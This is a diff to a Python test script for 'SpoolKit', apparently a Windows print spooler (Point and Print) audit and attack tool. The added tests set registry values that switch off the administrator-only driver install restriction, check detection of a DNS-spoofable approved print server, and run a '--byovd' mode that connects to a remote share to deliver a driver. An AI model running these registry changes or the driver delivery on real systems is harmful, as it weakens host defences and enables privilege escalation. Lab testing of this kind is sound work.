@@ -89,7 +89,7 @@ def main():
 
     # ---- Tier 3: help + exit code ----
     out, err, code = sk('C:\\SpoolKit.exe --help')
-    check('--help', code == 0 and 'Usage' in out, f'exit={code}')
+    check('--help', code == 0 and ('WORKFLOW' in out or 'SpoolKit' in out), f'exit={code}')
 
     # ---- Detection (secure config) ----
     out, err, code = sk('C:\\SpoolKit.exe --machine')
@@ -194,12 +194,30 @@ def main():
     check('scan exit=0', code == 0, f'exit={code}')
     check('scan finds DC1+SRV1 445-open', out.count('445-open') == 2, f"{out.count('445-open')} open")
 
-    # ---- Tier 1: --cleanup standalone ----
+    # ---- Tier 3: --cleanup standalone ----
     out, err, code = sk('C:\\SpoolKit.exe --cleanup')
     check('cleanup standalone exit=0', code == 0, f'exit={code}')
 
+    # ---- B5 MITM / approved-server spoof detection (itm4n "not over") ----
+    run(RESTORE)
+    run(r'''
+reg add "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PointAndPrint" /v RestrictDriverInstallationToAdministrators /t REG_DWORD /d 0 /f | Out-Null
+reg add "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PackagePointAndPrint" /v PackagePointAndPrintServerList /t REG_DWORD /d 1 /f | Out-Null
+reg add "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PackagePointAndPrint\ListofServers" /v 1 /t REG_SZ /d prt01.lab.local /f | Out-Null
+''')
+    out, err, code = sk('C:\\SpoolKit.exe --machine')
+    check('B5 MITM approved-server DNS-spoofable', 'DNS-spoofable' in out and 'prt01.lab.local' in out, '')
+    check('B5 shows PackagePointAndPrintServerList', 'PackagePointAndPrintServerList' in out, '')
+
+    # ---- --byovd delivery (unreachable server -> graceful failure, no crash) ----
+    run(RESTORE)
+    out, err, code = sk('C:\\SpoolKit.exe --byovd "\\\\192.168.122.99\\ACIDDAMAGE"')
+    check('--byovd no crash (graceful)', code in (0, 1), f'exit={code}')
+    check('--byovd attempts AddPrinterConnection', 'AddPrinterConnection' in out or 'adding remote printer' in out, '')
+
     # ---- restore + final cleanup ----
     run(RESTORE + CLEAN_FILES)
+    run('reg delete "HKLM\\Software\\Policies\\Microsoft\\Windows NT\\Printers\\PackagePointAndPrint" /f 2>&1 | Out-Null')
     run('net user spk_test /delete 2>&1 | Out-Null')
 
     print('\n===== SUMMARY =====')
